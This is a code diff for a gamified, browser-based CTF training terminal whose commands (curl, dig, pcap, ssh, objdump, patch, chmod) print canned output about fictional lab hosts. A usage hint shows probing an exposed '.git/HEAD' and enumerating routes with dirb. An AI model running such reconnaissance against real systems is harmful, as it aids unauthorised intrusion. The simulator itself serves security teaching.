+          printLine('[USAGE] curl [-i] http://10.10.14.11/  |  curl http://10.10.50.90/.git/HEAD  (Run "dirb 10.10.14.11" to discover routes!)', 'warn');
+          return true;
+        }
+        const sb = global.FS_VLAB_SANDBOX || {};
+        const normUrl = rawUrl.replace(/^https:\/\//i, 'http://').replace(/:8443\b|:443\b|:80\b/, '')
+          .replace(/lab-vault-01\.fs\.local/i, '10.10.14.11')
+          .replace(/lab-api-0[23]\.fs\.local/i, '10.10.20.22')
+          .replace(/lab-cloud-0[35]\.fs\.local/i, '10.10.30.33')
+          .replace(/lab-waf-06\.fs\.local/i, '10.10.35.60')
+          .replace(/lab-bounty-09\.fs\.local/i, '10.10.50.90');
+        const route = (sb.httpRoutes || {})[normUrl] || (sb.httpRoutes || {})[`${normUrl}/`];
+        if (!route) {
+          playHudSfx('tty-deny');
+          printLine(`[CURL 404] Endpoint "${rawUrl}" not found in authorized Cyber-Range HTTP lab. Run "dirb 10.10.14.11" or "dirb 10.10.50.90" to list valid endpoints!`, 'warn');
+          return true;
+        }
+        playHudSfx('tty-exec');
+        printLine(`HTTP/2 ${route.status}  (${normUrl})`, 'ok');
+        (route.headers || []).forEach((h) => printLine(`< ${h}`, 'access'));
+        printLine('', 'dim');
+        (route.body || []).forEach((b) => printLine(b, 'sys'));
+        return true;
+      }
+      if (cmd === 'dig' || cmd === 'nslookup') {
+        const dom = restArgs.replace(/(?:^|\s)(?:TXT|A|CNAME|AXFR|ANY|\+\S+)/gi, ' ').trim().toLowerCase();
+        const sb = global.FS_VLAB_SANDBOX || {};
+        const recs = (sb.dnsZones || {})[dom];
+        if (!recs) {
+          printLine(`[DIG] Available authorized DNS lab zones: ${Object.keys(sb.dnsZones || {}).join(', ')} (e.g. "dig mirage.fs.local")`, 'warn');
+          return true;
+        }
+        playHudSfx('tty-exec');
+        printLine(`=== [FS-DIG AUTHORIZED DNS LAB // ${dom}] ===`, 'ok');
+        recs.forEach((r) => printLine(`  ${r}`, 'sys'));
+        return true;
+      }
+      if (cmd === 'pcap' || cmd === 'tshark' || cmd === 'tcpdump') {
+        const sb = global.FS_VLAB_SANDBOX || {};
+        const pcaps = sb.pcaps || {};
+        const fn = restArgs.trim().replace(/^.*\//, '').toLowerCase();
+        if (!fn || fn === 'list' || !pcaps[fn]) {
+          playHudSfx('tty-exec');
+          printLine(`=== [VIRTUAL PCAP CAPTURES (/captures/)] ===`, 'ok');
+          Object.keys(pcaps).forEach((k) => printLine(`  • ${k.padEnd(22)} -> run: pcap ${k}`, 'access'));
+          return true;
+        }
+        playHudSfx('tty-exec');
+        printLine(`=== [PCAP PACKET DISSECTION // ${fn}] ===`, 'ok');
+        pcaps[fn].forEach((ln) => printLine(ln, ln.startsWith('#') ? 'access' : 'sys'));
+        return true;
+      }
+      if (cmd === 'ssh') {
+        const isLabSsh = /10\.10\.|fs\.local|lab-|bastion/i.test(restArgs);
+        if (terminalUnlocked && !adminArenaMode && !isLabSsh) return false;
+        if (!restArgs.trim()) {
+          printLine('[USAGE] ssh -J bastion@10.10.24.10 analyst@10.10.60.55  (ProxyJump bastion tunnel!)', 'warn');
+          return true;
+        }
+        playHudSfx('tty-exec');
+        if (/-j\s+\S+/i.test(restArgs)) {
+          printLine('[SSH ProxyJump] Establishing encrypted outer tunnel -> bastion@10.10.24.10 (Ed25519 key stays local)...', 'sys');
+          printLine('[✓ PROXYJUMP TUNNEL VERIFIED] Connected cleanly to target without exposing private key on jump host!', 'ok');
+          tryAutoVerifyLiveAction(cleaned);
+          return true;
+        }
+        printLine(`[SSH LAB] Connected banner probe to ${restArgs.trim()} (OpenSSH 9.6p1 Debian — Tip: use "-J bastion@10.10.24.10" for zero-trust bastion jump!).`, 'access');
+        tryAutoVerifyLiveAction(cleaned);
+        return true;
+      }
+      if (cmd === 'tls-cert' || cmd === 'sslscan' || cmd === 'ct-logs') {
+        const sb = global.FS_VLAB_SANDBOX || {};
+        const certs = sb.tlsCerts || {};
+        const h = restArgs.trim().toLowerCase();
+        if (!h || h === 'list' || !certs[h]) {
+          printLine(`=== [OSINT TLS CERTIFICATE TRANSPARENCY LAB] ===`, 'ok');
+          Object.keys(certs).forEach((k) => printLine(`  • tls-cert ${k}`, 'access'));
+          return true;
+        }
+        playHudSfx('tty-exec');
+        printLine(`=== [TLS CERTIFICATE & CT-LOG INSPECTION // ${h}] ===`, 'ok');
+        certs[h].forEach((ln) => printLine(`  ${ln}`, 'sys'));
+        return true;
+      }
+      if (cmd === 'whois-lab' || cmd === 'whois' || cmd === 'rdap') {
+        const sb = global.FS_VLAB_SANDBOX || {};
+        const recs = sb.whoisRecords || {};
+        const ip = restArgs.trim();
+        if (!ip || ip === 'list' || !recs[ip]) {
+          printLine('=== [OSINT AUTHORIZED WHOIS / ASN LAB] ===', 'ok');
+          Object.keys(recs).forEach((k) => printLine(`  • whois-lab ${k}`, 'access'));
+          return true;
+        }
+        playHudSfx('tty-exec');
+        printLine(`=== [WHOIS / ASN DOSSIER // ${ip}] ===`, 'ok');
+        recs[ip].forEach((ln) => printLine(`  ${ln}`, 'sys'));
+        return true;
+      }
+      if (cmd === 'git-log' || cmd === 'gitlog') {
+        const sb = global.FS_VLAB_SANDBOX || {};
+        playHudSfx('tty-exec');
+        printLine('=== [OSINT PUBLIC REPO COMMIT HISTORY // git log -p] ===', 'ok');
+        (sb.gitLogs || []).forEach((ln) => printLine(`  ${ln}`, ln.includes('FS{') ? 'warn' : 'sys'));
+        return true;
+      }
+      if (cmd === 'exiftool' || cmd === 'binwalk' || cmd === 'stego') {
+        const sb = global.FS_VLAB_SANDBOX || {};
+        const stMap = sb.stego || {};
+        const toks = restArgs.trim().split(/\s+/).filter(Boolean);
+        let mode = cmd === 'stego' ? (toks[0] || '').toLowerCase() : cmd;
+        let fn = (cmd === 'stego' ? (toks[1] || toks[0] || '') : (toks[0] || '')).replace(/^.*\//, '').toLowerCase();
+        if (!fn || fn === 'list' || !stMap[fn]) {
+          playHudSfx('tty-exec');
+          printLine('=== [STEGO & MEDIA FORENSICS LAB (/stego/)] ===', 'ok');
+          Object.keys(stMap).forEach((k) => printLine(`  • ${k.padEnd(20)} -> exiftool ${k} | binwalk ${k} | stego lsb ${k}`, 'access'));
+          return true;
+        }
+        const art = stMap[fn];
+        playHudSfx('tty-exec');
+        if (mode === 'exiftool') {
+          printLine(`=== [EXIFTOOL METADATA // ${fn}] ===`, 'ok');
+          (art.exif || []).forEach((l) => printLine(`  ${l}`, 'sys'));
+        } else if (mode === 'binwalk') {
+          printLine(`=== [BINWALK SIGNATURE SCAN // ${fn}] ===`, 'ok');
+          (art.binwalk || []).forEach((l) => printLine(`  ${l}`, 'sys'));
+        } else {
+          printLine(`=== [STEGO EXTRACTOR (${mode.toUpperCase()}) // ${fn}] ===`, 'ok');
+          printLine(`  ${art.lsb}`, 'access');
+        }
+        return true;
+      }
+      if (cmd === 'objdump' || cmd === 'disasm' || cmd === 'decompile' || cmd === 'radare') {
+        const sb = global.FS_VLAB_SANDBOX || {};
+        const revMap = sb.reversing || {};
+        const fn = restArgs.trim().replace(/^.*\//, '').toLowerCase();
+        if (!fn || fn === 'list' || !revMap[fn]) {
+          playHudSfx('tty-exec');
+          printLine('=== [REVERSING STATIC ANALYSIS LAB (/reversing/)] ===', 'ok');
+          Object.entries(revMap).forEach(([k, v]) => printLine(`  • ${k.padEnd(20)} — ${v.summary}  (objdump / decompile ${k})`, 'access'));
+          return true;
+        }
+        const art = revMap[fn];
+        playHudSfx('tty-exec');
+        const isDecomp = cmd === 'decompile';
+        printLine(`=== [${isDecomp ? 'DECOMPILER PSEUDOCODE' : 'DISASSEMBLY'} // ${fn}] ===`, 'ok');
+        (isDecomp ? art.pseudocode : art.disasm).forEach((l) => printLine(`  ${l}`, 'sys'));
+        return true;
+      }
+      if (cmd === 'checksec' || cmd === 'gdb-lab' || cmd === 'gdb') {
+        const sb = global.FS_VLAB_SANDBOX || {};
+        const binMap = sb.binaries || {};
+        const fn = restArgs.trim().replace(/^.*\//, '').toLowerCase();
+        if (!fn || fn === 'list' || !binMap[fn]) {
+          playHudSfx('tty-exec');
+          printLine('=== [BINARY DEFENSE & MEMORY SAFETY LAB (/binary/)] ===', 'ok');
+          Object.keys(binMap).forEach((k) => printLine(`  • ${k.padEnd(20)} -> checksec ${k} | gdb-lab ${k}`, 'access'));
+          return true;
+        }
+        const art = binMap[fn];
+        playHudSfx('tty-exec');
+        const isGdb = cmd !== 'checksec';
+        printLine(`=== [${isGdb ? 'GDB STACK/MEMORY AUDIT' : 'CHECKSEC MITIGATION AUDIT'} // ${fn}] ===`, 'ok');
+        (isGdb ? art.gdb : art.checksec).forEach((l) => printLine(`  ${l}`, /VULNERABLE|WEAK|BUG/i.test(l) ? 'warn' : 'sys'));
+        return true;
+      }
+      if (cmd === 'apk-inspect' || cmd === 'plist-inspect' || cmd === 'firmware-inspect') {
+        const sb = global.FS_VLAB_SANDBOX || {};
+        const mhMap = sb.mobileHw || {};
+        const fn = restArgs.trim().replace(/^.*\//, '').toLowerCase();
+        if (!fn || fn === 'list' || !mhMap[fn]) {
+          playHudSfx('tty-exec');
+          printLine('=== [MOBILE & HARDWARE SECURITY LAB (/mobile-hw/)] ===', 'ok');
+          Object.keys(mhMap).forEach((k) => printLine(`  • ${k.padEnd(22)} -> ${cmd} ${k}`, 'access'));
+          return true;
+        }
+        playHudSfx('tty-exec');
+        mhMap[fn].forEach((l) => printLine(l, /CRITICAL|HIGH/i.test(l) ? 'warn' : 'sys'));
+        return true;
+      }
+      if (cmd === 'isolate') {
+        const host = restArgs.trim().toLowerCase() || 'lab-soc-10';
+        vlabState.isolatedHosts.add(host);
+        playHudSfx('tty-auth-ok');
+        printLine(`[✓ EDR HOST ISOLATION ACTIVE // ${host}] All lateral SMB/SSH & external C2 egress cut — forensic EDR management channel & volatile RAM preserved!`, 'ok');
+        tryAutoVerifyLiveAction(cleaned);
+        return true;
+      }
+      if (cmd === 'patch') {
+        const pArgs = restArgs.trim();
+        if (!pArgs) {
+          printLine('[USAGE] patch <service> <hardening-rule>  (e.g. "patch nginx hsts=on", "patch ssh PermitRootLogin=no", "patch redis bind=127.0.0.1")', 'warn');
+          return true;
+        }
+        const key = pArgs.toLowerCase().replace(/\s+/g, ':');
+        vlabState.patched.add(key);
+        // Live-update related virtual sockets & config files so workstation reflects the fix!
+        if (/^postgres\s+bind=127\.0\.0\.1$/i.test(pArgs)) {
+          vlabState.sockets.forEach((s) => { if (s.proc === 'postgres') { s.local = '127.0.0.1:5432'; s.note = 'HARDENED — loopback only'; } });
+        } else if (/^redis\s+bind=127\.0\.0\.1$/i.test(pArgs)) {
+          vlabState.sockets.forEach((s) => { if (s.proc === 'redis-server') { s.local = '127.0.0.1:6379'; s.note = 'HARDENED — loopback only'; } });
+        } else if (/^nginx\s+/i.test(pArgs) && vlabState.files['/etc/nginx/nginx.conf']) {
+          vlabState.files['/etc/nginx/nginx.conf'].lines.push(`# [✓ HARDENED LIVE] ${pArgs}`);
+        } else if (/^ssh\s+/i.test(pArgs) && vlabState.files['/etc/ssh/sshd_config']) {
+          vlabState.files['/etc/ssh/sshd_config'].lines.push(`# [✓ HARDENED LIVE] ${pArgs}`);
+        } else if (/^sysctl\s+/i.test(pArgs) && vlabState.files['/etc/sysctl.conf']) {
+          vlabState.files['/etc/sysctl.conf'].lines.push(`# [✓ HARDENED LIVE] ${pArgs}`);
+        } else if (/^vpn\s+killswitch/i.test(pArgs)) {
+          vlabState.patched.add('vpn:killswitch');
+        }
+        playHudSfx('tty-auth-ok');
+        printLine(`[✓ HARDENING PATCH APPLIED & RELOADED] ${pArgs} — Security posture verified!`, 'ok');
+        if (!tryAutoVerifyLiveAction(cleaned)) {
+          printLine('[INFO] Patch applied to workstation-01 state. Check your active quest ("quest") or run "hop next"!', 'dim');
+        }
         return true;
       }
       if (cmd === 'autodecode' || cmd === 'magic' || cmd === 'auto') {
@@ -6517,19 +7206,23 @@
         return true;
       }
       if (cmd === 'chmod') {
-        const rawOct = restArgs.trim();
-        if (!/^[0-7]{3,4}$/.test(rawOct)) { printLine('[USAGE] chmod <3-or-4-digit octal> (e.g. chmod 4755)', 'warn'); return true; }
+        const mFile = restArgs.trim().match(/^([0-7]{3,4})(?:\s+(\S+))?$/);
+        if (!mFile) { printLine('[USAGE] chmod <octal> [path]  (e.g. "chmod 600 ~/.ssh/id_ed25519" or "chmod 4755")', 'warn'); return true; }
+        const rawOct = mFile[1];
+        const targetPath = mFile[2] || '';
         const pad4 = rawOct.length === 3 ? `0${rawOct}` : rawOct;
+        const sym = formatOctalToSymbolic(pad4);
         const sp = Number(pad4[0]);
-        const tri = (d, sBit, sChar) => {
-          const r = (d & 4) ? 'r' : '-';
-          const w = (d & 2) ? 'w' : '-';
-          const x = (d & 1) ? 'x' : '-';
-          if (!sBit) return r + w + x;
-          return r + w + (x === 'x' ? sChar : sChar.toUpperCase());
-        };
-        const sym = `-${tri(Number(pad4[1]), sp & 4, 's')}${tri(Number(pad4[2]), sp & 2, 's')}${tri(Number(pad4[3]), sp & 1, 't')}`;
         const flags = [sp & 4 ? 'SUID' : '', sp & 2 ? 'SGID' : '', sp & 1 ? 'STICKY' : ''].filter(Boolean).join(', ') || 'Standard';
+        if (targetPath) {
+          const resolved = resolveVlabFile(targetPath);
+          if (!resolved) { playHudSfx('tty-deny'); printLine(`[CHMOD] Virtual file not found: ${targetPath}`, 'warn'); return true; }
+          resolved.entry.mode = pad4;
+          playHudSfx('tty-auth-ok');
+          printLine(`[✓ CHMOD ${pad4} APPLIED] ${resolved.path} -> ${sym} (${flags})`, 'ok');
+          tryAutoVerifyLiveAction(cleaned);
+          return true;
+        }
         playHudSfx('tty-exec');
         printLine(`[CHMOD ${pad4}] Symbolic: ${sym}  |  Special Bits: ${flags}`, 'ok');
         return true;
@@ -6697,10 +7390,10 @@
       bootPlayed = true;
       playHudSfx('tty-boot');
       streamLines([
-        [`FuturisticSoftwares :: FS-OS // TERMINALDECK ${CTF_QUEST_CHAIN.length}-QUEST BIG ARENA REV 5.0`, 'ok'],
-        [`Operator: Team White Hat // ${CTF_QUEST_CHAIN.length} Original Quests • 5 Cyber-Range Boxes • 15 Bounty Cases • 21 Tools`, 'sys'],
-        [`> Conquer ALL ${CTF_QUEST_CHAIN.length} challenges (Rank 9 CISO Grandmaster) to unlock FULL UNRESTRICTED WORLD Global Cyber-Intel!`, 'access'],
-        [`Type "quests", "boxes", "bounties", "world-preview", "hop <1-${CTF_QUEST_CHAIN.length}>", or "tools" to begin.`, 'dim']
+        [`FuturisticSoftwares :: FS-OS // TERMINALDECK ${CTF_QUEST_CHAIN.length}-MISSION HANDS-ON CTF ARENA REV 6.0`, 'ok'],
+        [`9 Categories: Web • Crypto • Forensics • OSINT • Reversing • Pwn Defense • Stego • Misc • Mobile/HW`, 'sys'],
+        [`> Execute real Linux/Defense commands LIVE (chmod, kill, ufw, patch, nmap, curl, pcap) + capture original FS{...} flags!`, 'access'],
+        [`Type "path" (Beginner Path), "quests", "boxes", "notes", "codec", or "tools" to begin.`, 'dim']
       ], 95);
     }
 
@@ -6977,9 +7670,11 @@
         const ch = getActiveCtfChallenge();
         reportTerminalProbe(cleaned, 'CHALLENGE_HINT');
         if (activeQuest && !ctfQuestState.solvedQuests.includes(activeQuest.id)) {
-          printLine(`[QUEST HINT // ${activeQuest.id} (${activeQuest.tierLabel})] ${activeQuest.hint}`, 'sys');
-          if (activeQuest.toolHint && activeQuest.toolHint !== 'status') {
-            printLine(`[SUGGESTED CLI TOOL] Try built-in "${activeQuest.toolHint}" or "codec" (run "tools" for syntax) • Submit via "flag <answer>"`, 'dim');
+          printLine(`[QUEST HINT // ${activeQuest.id} (${activeQuest.tierLabel} • ${activeQuest.category || activeQuest.domain})] ${activeQuest.hint}`, 'sys');
+          if (activeQuest.missionType === 'live-action') {
+            printLine(`[⚡ LIVE ACTION MISSION] Execute the real terminal command directly in TTY0 — NO "flag" command needed!`, 'ok');
+          } else if (activeQuest.toolHint && activeQuest.toolHint !== 'status') {
+            printLine(`[SUGGESTED CLI TOOL] Try built-in "${activeQuest.toolHint}" or "codec" (run "tools" for all 95+ commands) • Submit via "flag <FS{...}>"`, 'dim');
           }
           return;
         }
@@ -7023,72 +7718,17 @@
           return;
         }
 
-        // 1. Check 200-Challenge Real-Time Cybersecurity Training Campaign FIRST!
+        // 1. Check 250-Mission Hands-On CTF Campaign FIRST (Active Quest OR any unlocked unsolved unique FS{...} flag!)
         if (activeQuest && isQuestUnlocked(activeQuest) && activeQuest.answers.includes(attempt)) {
-          const alreadyDone = ctfQuestState.solvedQuests.includes(activeQuest.id);
-          const prevRank = ctfQuestState.rank;
-          const nowIso = new Date().toISOString();
-          if (!ctfQuestState.startedAt) ctfQuestState.startedAt = nowIso;
-          if (!alreadyDone) {
-            ctfQuestState.solvedQuests.push(activeQuest.id);
-            if (!ctfQuestState.solvedMeta) ctfQuestState.solvedMeta = {};
-            ctfQuestState.solvedMeta[activeQuest.id] = { ts: nowIso };
-            ctfQuestState.xp += activeQuest.xp;
-            ctfQuestState.rank = computeCtfRank(ctfQuestState.solvedQuests, ctfQuestState.xp);
-            if (ctfQuestState.solvedQuests.length >= CTF_QUEST_CHAIN.length && !ctfQuestState.completedAt) {
-              ctfQuestState.completedAt = nowIso;
-            }
-          }
-          const rankedUp = ctfQuestState.rank > prevRank;
-          const nextQ = findNextUnsolvedQuest(activeQuest.tier, activeQuest.num) || findNextUnsolvedQuest('', activeQuest.num);
-          if (nextQ) ctfQuestState.activeQuestNum = nextQ.num;
-          saveCtfQuestState();
-          syncCtfLeaderboardProfile();
-          playHudSfx('tty-auth-ok');
-          reportTerminalProbe(cleaned, ctfQuestState.rank >= 3 && prevRank < 3 ? 'CHALLENGE_SOLVED' : 'CHALLENGE_STAGE_CLEARED', {
-            challengeId: activeQuest.id,
-            challengeTopic: activeQuest.title,
-            challengeStage: ctfQuestState.rank
-          });
-          printLine(
-            alreadyDone
-              ? `[✓ ALREADY SOLVED // ${activeQuest.id}] Permanently marked SOLVED (${ctfQuestState.solvedQuests.length}/${CTF_QUEST_CHAIN.length} • ${ctfQuestState.xp} XP).`
-              : `[✓ SOLVED // ${activeQuest.id} • ${activeQuest.tierLabel}] +${activeQuest.xp} XP! (${ctfQuestState.solvedQuests.length}/${CTF_QUEST_CHAIN.length} Solved • ${ctfQuestState.xp.toLocaleString()}/${CTF_TOTAL_XP_POOL.toLocaleString()} XP)`,
-            'ok'
-          );
-          if (activeQuest.lesson) {
-            printLine(`[CAREER TAKEAWAY] ${activeQuest.lesson}`, 'sys');
-          }
-          if (rankedUp) {
-            const newDef = CTF_RANK_DEFS[ctfQuestState.rank];
-            printLine(`[★ RANK ELEVATION ★] Promoted to ${newDef.title}! Unlocked: ${newDef.unlock}`, 'ok');
-          }
-          if (typeof syncCtfMultiHudSeals === 'function') syncCtfMultiHudSeals();
-          if (typeof refreshCtfQuestHudPanel === 'function') refreshCtfQuestHudPanel();
-
-          // Trigger Real-Time Plot Twist Incident whenever trainee crosses a campaign milestone!
-          const milestoneTwist = !alreadyDone && FS_PLOT_TWISTS.find((t) => t.atSolved === ctfQuestState.solvedQuests.length && !(ctfQuestState.solvedTwists || []).includes(t.id));
-          if (milestoneTwist) {
-            printPlotTwistAlert(milestoneTwist, true);
-          }
-
-          if (ctfQuestState.solvedQuests.length >= CTF_QUEST_CHAIN.length || ctfQuestState.rank >= 9) {
-            if (getTerminalRole() !== 'admin' && getTerminalRole() !== 'user') setTerminalRole('user');
-            try {
-              global.dispatchEvent(new CustomEvent('fs:terminal-auth-changed', {
-                detail: { unlocked: isTerminalAuthorized(), fullWorldUnlocked: true, viewerUnlocked: true, role: getTerminalRole() || 'user' }
-              }));
-            } catch (_e) { /* ignore */ }
-            printLine(`[★ CISO GRANDMASTER WHITE-HAT ★] You conquered ALL ${CTF_QUEST_CHAIN.length}/${CTF_QUEST_CHAIN.length} Big Arena Challenges (${CTF_TOTAL_XP_POOL.toLocaleString()} XP)!`, 'ok');
-            printLine('[🌍 FULL WORLD ACCESS UNLOCKED] Live Cyber Warfare, Live Attacked Websites, Passive OSINT, Global Infrastructure & Real-Time Threat Globe are now FULLY OPEN! Type "world" or click the WORLD tab!', 'access');
-          } else if (ctfQuestState.rank >= 3 && getTerminalRole() !== 'user' && getTerminalRole() !== 'admin') {
-            grantVisitorClearance('Rank 3 Achieved — Sector Mirage & World Preview Unlocked', true);
-          } else if (nextQ && !milestoneTwist) {
-            printLine(`[AUTO-HOP -> ${nextQ.id} // ${nextQ.tierLabel} • ${nextQ.domain} • +${nextQ.xp} XP] ${nextQ.title}`, 'access');
-            printLine(`TASK: ${nextQ.prompt}`, 'sys');
-            printLine(`Tip: Solve via "flag <ans>", use "codec" for offline decoding, or skip via "hop next".`, 'dim');
-          }
+          completeActiveCtfQuest(activeQuest, 'flag', cleaned, false);
           return;
+        }
+        if (/^fs\{[a-z0-9_.-]{4,}\}$/i.test(attempt)) {
+          const matchedAny = CTF_QUEST_CHAIN.find((q) => isQuestUnlocked(q) && !ctfQuestState.solvedQuests.includes(q.id) && q.answers.includes(attempt));
+          if (matchedAny) {
+            completeActiveCtfQuest(matchedAny, 'flag', cleaned, true);
+            return;
+          }
         }
 
         // 2. Check 3-Layer 18-Module Randomized CTF Drill!
@@ -7182,23 +7822,22 @@
       if (cmd === 'help' && !terminalUnlocked) {
         const isVisitor = getTerminalRole() === 'user' || isFullWorldAuthorized();
         playHudSfx('tty-exec');
-        printLine(isVisitor ? `SECTOR MIRAGE & ${CTF_QUEST_CHAIN.length}-QUEST REAL-TIME TRAINING ARENA (mirage@fs-os):` : `${CTF_QUEST_CHAIN.length}-QUEST REAL-TIME CYBERSECURITY TRAINING ARENA (fs-os@tty0):`, 'ok');
-        printLine(`  quests [tier|page] — Browse all ${CTF_QUEST_CHAIN.length} challenges (easy | normal | hard | elite)`, 'ok');
-        printLine('  twist / sitrep     — Live Real-Time Plot Twist Incident & Campaign Sitrep ("respond A|B|C")', 'warn');
-        printLine('  codec / autodecode — Open Offline Crypto & Codec Lab UI or Auto-Decode multi-layer strings!', 'ok');
-        printLine('  boxes / scan <box> — Enumerate 5 Virtual Cyber-Range Machines (lab-vault-01..lab-soc-05)', 'access');
-        printLine('  bounties [1-5]     — Explore 50 Original Bug Bounty Triage Cases & CVSS v3.1 ("cvss")', 'access');
-        printLine('  world-preview      — Preview Real-Time Global Cyber Attacks inside WORLD (Full unlock at R9!)', 'ok');
-        printLine(`  hop <1-${CTF_QUEST_CHAIN.length}|next>   — Jump to any unlocked quest ("hop next" auto-skips solved tasks!)`, 'ok');
-        printLine(`  tracks / profile   — View career domains, XP (${CTF_TOTAL_XP_POOL.toLocaleString()} pool), Time Spent & Rank 0->9`, 'ok');
-        printLine('  wof / ranks        — View Official Wall of Fame (#1 WhiteHatDev, #2 TeamWhiteHat & Challengers)', 'ok');
-        printLine('  ls / cat <file>    — Inspect 14 virtual lab & forensic evidence files', 'sys');
-        printLine('  tools              — List all 35+ built-in offline encoders, decoders, encryptors & decryptors', 'sys');
-        printLine('  flag <ans> / hint  — Submit solution for XP & Rank elevation, or request a hint', 'ok');
+        printLine(isVisitor ? `SECTOR MIRAGE & ${CTF_QUEST_CHAIN.length}-MISSION FS-OS CYBER-RANGE ARENA (mirage@fs-os):` : `${CTF_QUEST_CHAIN.length}-MISSION FS-OS HANDS-ON CTF ARENA (9 CATEGORIES • fs-os@tty0):`, 'ok');
+        printLine('  path / notes       — Recommended Beginner Path (9 Categories) & Personal CTF Investigation Notebook', 'ok');
+        printLine(`  quests [cat|tier]  — Browse ${CTF_QUEST_CHAIN.length} missions (web|crypto|forensics|osint|reversing|pwn|stego|misc|mobile|live)`, 'ok');
+        printLine('  nmap / dirb / curl — Scan 12 Virtual Lab VMs, discover directories & inspect live HTTP headers/APIs', 'access');
+        printLine('  ls/cd/cat/grep/ps  — Real virtual Linux shell: ps aux, ss -tulnp, pcap, chmod, kill -9, rm, ufw, patch', 'access');
+        printLine('  dig / tls-cert     — OSINT Lab: passive DNS, CT-Log SANs, whois-lab, git-log', 'sys');
+        printLine('  objdump / checksec — Reversing & Binary Defense Lab: objdump, decompile, checksec, gdb-lab', 'sys');
+        printLine('  exiftool / binwalk — Stego & Mobile/HW Lab: exiftool, binwalk, stego, apk-inspect, firmware-inspect', 'sys');
+        printLine('  codec / autodecode — 67-Tool Offline Crypto & Codec Workbench (ROT13..AES-256-GCM..XOR Brute 256)', 'ok');
+        printLine('  vpn-guide / boxes  — Lab VPN Setup (WireGuard/OpenVPN) -> Unlock all 12 Isolated 10.10.x.x Lab VMs', 'warn');
+        printLine(`  hop <1-${CTF_QUEST_CHAIN.length}|next>   — Jump to any mission • Live Action missions auto-verify on command!`, 'ok');
+        printLine('  twist / wof / rank — Live Incident Plot Twists, Official Wall of Fame (#1 WhiteHatDev) & Career Rank', 'sys');
         if (isVisitor) {
           printLine('  world / vdisplay / cctv / anon / browser / leak / logout — Unlocked modules', 'ok');
         }
-        printLine('  nav / status / clear / exit — Public GPS Navigator, terminal stats, or close deck', 'dim');
+        printLine('  tools / nav / status / clear / exit — Full 95+ tool list, GPS Nav, or close deck', 'dim');
         return;
       }
 
@@ -12147,7 +12786,7 @@
           className: 'cmd-vapp-pre',
           text: labVpnState.connected
             ? `[CYBERRANGE LAB v1.0 // VPN CONNECTED: ${labVpnState.iface} (${labVpnState.assignedIp})]\nSelect any of the 12 Virtual Lab Machines below to enumerate ports, inspect defensive hardening blueprints, or hop directly to its quests in TTY0!`
-            : '[🔒 LAB VPN SETUP REQUIRED FOR VMs #2..#12]\nJust like HackTheBox Starting Point, configure & connect your WireGuard Lab VPN first! Click "🔐 SETUP LAB VPN (VPN / WG)" below — or explore Starter VM #01 (lab-vault-01) right now.'
+            : '[🔒 LAB VPN SETUP REQUIRED FOR VMs #2..#12]\nConfigure & connect your isolated FS-OS WireGuard Lab VPN first! Click "🔐 SETUP LAB VPN (VPN / WG)" below — or explore Starter VM #01 (lab-vault-01) right now.'
         });
         const renderLabMachines = () => {
           labListEl.textContent = '';
@@ -13915,10 +14554,12 @@
       ctfDockToggleBtns.push(dockBtn);
     });
 
-    // Interactive Pop-Out 100-Quest Explorer Modal inside Multi-HUD Stage
+    // Interactive Pop-Out 250-Mission 9-Category Explorer Modal inside Multi-HUD Stage
     let ctfExplorerFilter = 'all';
+    let ctfExplorerCatFilter = 'ALL';
     const ctfExplorerListEl = SEC.el('div', { className: 'cmd-ctf-explorer-list' });
     const ctfExplorerFilterBtns = [];
+    const ctfExplorerCatBtns = [];
     let ctfExplorerHideSolved = false;
     function renderCtfExplorerModal() {
       ctfExplorerListEl.textContent = '';
@@ -13927,16 +14568,28 @@
       const filtered = CTF_QUEST_CHAIN.filter((q) => {
         if (ctfExplorerFilter === 'bounty') {
           if (q.num < 136 || q.num > 185) return false;
+        } else if (ctfExplorerFilter === 'live') {
+          if (q.missionType !== 'live-action') return false;
         } else if (ctfExplorerFilter !== 'all' && q.tier !== ctfExplorerFilter) {
+          return false;
+        }
+        if (ctfExplorerCatFilter !== 'ALL' && (q.category || '') !== ctfExplorerCatFilter) {
           return false;
         }
         if (ctfExplorerHideSolved && solvedSet.has(q.id)) return false;
         return true;
       });
+      if (!filtered.length) {
+        ctfExplorerListEl.appendChild(SEC.el('div', {
+          className: 'cmd-ctf-qitem__meta',
+          text: 'No missions match this Tier + Category filter. Try switching Tier to "ALL" or disabling "HIDE SOLVED".'
+        }));
+      }
       filtered.forEach((q) => {
         const solved = solvedSet.has(q.id);
         const unlocked = isQuestUnlocked(q);
         const isAct = active && active.id === q.id;
+        const modeLabel = q.missionType === 'live-action' ? '⚡ LIVE CMD' : '🎯 LAB CTF';
         const item = SEC.el('button', {
           type: 'button',
           className: `cmd-ctf-qitem${solved ? ' is-solved' : ''}${isAct ? ' is-active' : ''}`,
@@ -13947,29 +14600,51 @@
           }
         }, [
           SEC.el('div', { className: 'cmd-ctf-qitem__top' }, [
-            SEC.el('span', { text: `${solved ? '✓' : (unlocked ? (isAct ? '►' : '○') : '🔒')} ${q.id} [${q.tierLabel}]` }),
+            SEC.el('span', { text: `${solved ? '✓' : (unlocked ? (isAct ? '►' : (q.missionType === 'live-action' ? '⚡' : '🎯')) : '🔒')} ${q.id} [${q.tierLabel}] • ${q.category || q.domain}` }),
             solved
               ? SEC.el('span', { className: 'cmd-ctf-solved-badge', text: `✓ SOLVED (+${q.xp} XP)` })
-              : SEC.el('span', { text: unlocked ? `+${q.xp} XP` : `RANK ${q.reqRank}+` })
+              : SEC.el('span', { text: unlocked ? `${modeLabel} • +${q.xp} XP` : `RANK ${q.reqRank}+` })
           ]),
           SEC.el('div', { className: 'cmd-ctf-qitem__title', text: q.title }),
-          SEC.el('div', { className: 'cmd-ctf-qitem__meta', text: `${q.domain} • Tool: ${q.toolHint || 'analysis'}` })
+          SEC.el('div', { className: 'cmd-ctf-qitem__meta', text: `Feel: ${q.difficultyFeel || 'Tactical'} • ${q.domain} • Tool: ${q.toolHint || 'lab'}` })
         ]);
         ctfExplorerListEl.appendChild(item);
       });
       ctfExplorerFilterBtns.forEach((b) => {
         b.classList.toggle('is-on', b.getAttribute('data-qtier') === ctfExplorerFilter);
       });
+      ctfExplorerCatBtns.forEach((b) => {
+        b.classList.toggle('is-on', b.getAttribute('data-qcat') === ctfExplorerCatFilter);
+      });
     }
 
-    ['all', 'easy', 'normal', 'hard', 'elite', 'bounty'].forEach((tierKey) => {
+    ['all', 'easy', 'normal', 'hard', 'elite', 'live', 'bounty'].forEach((tierKey) => {
       ctfExplorerFilterBtns.push(SEC.el('button', {
         type: 'button',
